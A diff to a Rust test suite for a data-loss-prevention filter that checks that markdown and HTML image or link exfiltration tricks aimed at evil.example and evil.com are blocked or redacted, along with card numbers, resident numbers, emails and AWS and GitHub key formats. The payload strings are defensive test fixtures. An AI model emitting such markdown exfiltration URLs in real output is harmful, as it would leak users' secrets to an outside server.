@@ -72,9 +72,10 @@ fn has(r: &Run, cat: &Category) -> bool {
 
 // ---------------------------------------------------------------- exfil
 
+/// Every channel blocks (0.1.0 fail-closed), to exercise URL parsing.
 fn exfil_block() -> DlpFactory {
     DlpFactory::new(&cfg(
-        "markdown_exfil: { action: block, url_allowlist: [\"*.corp.local\", \"img.trusted.example\"] }",
+        "markdown_exfil: { action: block, links: block, autoload_without_data: block, url_allowlist: [\"*.corp.local\", \"img.trusted.example\"] }",
     ))
     .unwrap()
 }
@@ -87,7 +88,7 @@ fn exfil_new_forms_blocked_in_every_chunking() {
         "![a [b] [c [d]]](https://evil.example/a.png?d=secret) 끝",
         "![a\nb](https://evil.example/a.png?d=secret)",
         "![a\\]b](https://evil.example/a.png?d=secret)",
-        "[link [nested]\ntext](https://evil.example/x?d=secret)",
+        "[link [nested]\ntext](https://evil.example/x?d=s3cr3tV4lue)",
         "![logo][r]\n\n[r]: https://evil.example/AKIA/s3cr3t/v4lue",
         "[r]: https://evil.example/s\n\n![logo][r]",
         "![logo][]\n\n[logo]: <https://evil.example/q>",
@@ -100,7 +101,7 @@ fn exfil_new_forms_blocked_in_every_chunking() {
         "[data](https://evil.example/p/deadbeef12345678)",
         "![x](https://c2VjcmV0LWRhdGE.evil.example/x.png)",
         "![x](<https://evil.example/a.png> \"title\")",
-        "[a](https://evil.example/x?d=1 'tit)le')",
+        "[a](https://evil.example/x?d=c2VjcmV0 'tit)le')",
         "![x](  https://evil.example/a.png\n)",
         "<img src=\"https://evil.example/x.png\">",
         "<IMG SRC=https://evil.example/x.png alt=a>",
@@ -136,7 +137,7 @@ fn exfil_whatwg_url_forms_blocked_in_every_chunking() {
         r"![x](https://evil.com\.corp.local/x?d=SECRET)",
         r#"<img src="https://evil.com\.corp.local/x?d=SECRET">"#,
         "![x](https://evil.com%5C.corp.local/x?d=SECRET)",
-        r"[data](https:\\evil.com/?d=secret)",
+        r"[data](https:\\evil.com/?d=s3cr3tV4lue)",
         "![a][r]\n\n[r]: \\\\evil.com/x",
         "![a][r]\n\n[r]: https:evil.com/x",
         r#"<div style="background:url(https:\\evil.com/x)">x</div>"#,
@@ -202,7 +203,10 @@ fn exfil_benign_untouched_in_every_chunking() {
 
 #[test]
 fn exfil_redact_nested_and_refdef() {
-    let f = DlpFactory::new(&cfg("markdown_exfil: { action: redact }")).unwrap();
+    let f = DlpFactory::new(&cfg(
+        "markdown_exfil: { action: redact, links: redact, autoload_without_data: redact }",
+    ))
+    .unwrap();
     let r = run_all(&f, "앞 ![a[b]c](https://evil.example/a.png?d=secret) 뒤");
     assert!(!r.text.contains("evil.example"), "{}", r.text);
     assert!(r.text.starts_with("앞 ") && r.text.ends_with(" 뒤"));
@@ -219,9 +223,9 @@ fn exfil_redact_nested_and_refdef() {
 
 #[test]
 fn exfil_text_longer_than_cap_still_flags_query_links() {
-    let f = DlpFactory::new(&cfg("markdown_exfil: { action: block }")).unwrap();
+    let f = DlpFactory::new(&cfg("markdown_exfil: { action: block, links: block }")).unwrap();
     let pad = "a".repeat(3000);
-    let s = format!("[{pad}](https://evil.example/x?d=secret)");
+    let s = format!("[{pad}](https://evil.example/x?d=s3cr3tV4lue)");
     assert!(run(&f, &s, 7).blocked);
 }
 
@@ -271,15 +275,15 @@ fn pii_separator_and_fullwidth_variants_redacted() {
         );
     }
     let card = [
-        "4111.1111.1111.1111",
-        "4111 1111 1111 1111",
-        "4111-1111-1111-1111",
-        "4111 - 1111 - 1111 - 1111",
-        "4111/1111/1111/1111",
-        "4 1 1 1 1 1 1 1 1 1 1 1 1 1 1 1",
-        "４１１１－１１１１－１１１１－１１１１",
-        "4111.1111 1111-1111",
-        "4111111111111111",
+        "4539.5787.6362.1486",
+        "4539 5787 6362 1486",
+        "4539-5787-6362-1486",
+        "4539 - 5787 - 6362 - 1486",
+        "4539/5787/6362/1486",
+        "4 5 3 9 5 7 8 7 6 3 6 2 1 4 8 6",
+        "４５３９－５７８７－６３６２－１４８６",
+        "4539.5787 6362-1486",
+        "4539578763621486",
     ];
     for v in card {
         let r = run_all(&f, &format!("카드 {v} 결제"));
@@ -290,11 +294,11 @@ fn pii_separator_and_fullwidth_variants_redacted() {
             r.text
         );
         assert!(
-            !r.text.contains("1111 1111") && !r.text.contains("1111.1111"),
+            !r.text.contains("5787 6362") && !r.text.contains("5787.6362"),
             "{v}: {}",
             r.text
         );
-        assert!(!r.text.contains("１１１１"), "{v}: {}", r.text);
+        assert!(!r.text.contains("５７８７"), "{v}: {}", r.text);
     }
     let phone = [
         "010.1234.5678",
@@ -342,19 +346,19 @@ fn pii_separator_and_fullwidth_variants_redacted() {
 #[test]
 fn pii_fullwidth_at_email_and_full_mask_option() {
     let f = DlpFactory::new(&cfg("pii: { rrn: redact, email: redact }")).unwrap();
-    let r = run_all(&f, "메일 hong.gildong＠example.com 입니다");
+    let r = run_all(&f, "메일 hong.gildong＠corp.co.kr 입니다");
     assert!(!r.text.contains("hong.gildong"), "{}", r.text);
-    assert!(r.text.contains("h***@example.com"), "{}", r.text);
+    assert!(r.text.contains("h***@corp.co.kr"), "{}", r.text);
     let opts = DlpOptions {
         pii_mask: PiiMask::Full,
         ..Default::default()
     };
     let full =
         DlpFactory::with_options(&cfg("pii: { rrn: redact, email: redact }"), &opts).unwrap();
-    let r = run_all(&full, "주민번호 900101-1234568, 메일 kim@example.com 끝");
+    let r = run_all(&full, "주민번호 900101-1234568, 메일 kim@corp.co.kr 끝");
     assert!(r.text.contains("******-*******"), "{}", r.text);
     assert!(
-        r.text.contains("***@example.com") && !r.text.contains("k***"),
+        r.text.contains("***@corp.co.kr") && !r.text.contains("k***"),
         "{}",
         r.text
     );
@@ -368,11 +372,11 @@ fn pii_block_action_blocks_tolerant_card() {
     let f = DlpFactory::new(&cfg("pii: { card: block }")).unwrap();
     for n in 1..=16 {
         assert!(
-            run(&f, "번호는 4111.1111.1111.1111 입니다", n).blocked,
+            run(&f, "번호는 4539.5787.6362.1486 입니다", n).blocked,
             "chunk {n}"
         );
         assert!(
-            run(&f, "번호는 ４１１１ １１１１ １１１１ １１１１ 입니다", n).blocked,
+            run(&f, "번호는 ４５３９ ５７８７ ６３６２ １４８６ 입니다", n).blocked,
             "chunk {n}"
         );
     }
@@ -609,11 +613,11 @@ fn secrets_normalized_views_block() {
     let f = secrets("block");
     let gh = "A1b2C3d4E5f6G7h8I9j0K1l2M3n4O5p6Q7r8";
     let cases = [
-        "key AKIA IOSF ODNN 7EXA MPLE 입니다".to_string(),
-        "key AKIA-IOSFODNN7EXAMPLE 입니다".to_string(),
-        "key AKIA - IOSF - ODNN - 7EXA - MPLE".to_string(),
-        "key ＡＫＩＡＩＯＳＦＯＤＮＮ７ＥＸＡＭＰＬＥ 입니다".to_string(),
-        "key AKIA\u{200B}IOSFODNN7EXAMPLE 입니다".to_string(),
+        "key AKIA 2E3M ZQ7X K5PL RT4W 입니다".to_string(),
+        "key AKIA-2E3MZQ7XK5PLRT4W 입니다".to_string(),
+        "key AKIA - 2E3M - ZQ7X - K5PL - RT4W".to_string(),
+        "key ＡＫＩＡ２Ｅ３ＭＺＱ７ＸＫ５ＰＬＲＴ４Ｗ 입니다".to_string(),
+        "key AKIA\u{200B}2E3MZQ7XK5PLRT4W 입니다".to_string(),
         format!("token gh\x70_ {} {} {}", &gh[..12], &gh[12..24], &gh[24..]),
         format!("token gh\x70_{}-{}", &gh[..18], &gh[18..]),
         format!("token gh\x70.{}", gh),
@@ -638,9 +642,9 @@ fn secrets_normalized_views_block() {
         assert!(has(&r, &Category::Secret), "{s}");
     }
     let f = secrets("redact");
-    let r = run_all(&f, "앞 AKIA IOSF ODNN 7EXA MPLE 뒤");
+    let r = run_all(&f, "앞 AKIA 2E3M ZQ7X K5PL RT4W 뒤");
     assert_eq!(r.text, "앞 [REDACTED:aws_access_key] 뒤");
-    let r = run_all(&f, "앞 ＡＫＩＡＩＯＳＦＯＤＮＮ７ＥＸＡＭＰＬＥ 뒤");
+    let r = run_all(&f, "앞 ＡＫＩＡ２Ｅ３ＭＺＱ７ＸＫ５ＰＬＲＴ４Ｗ 뒤");
     assert_eq!(r.text, "앞 [REDACTED:aws_access_key] 뒤");
 }
 
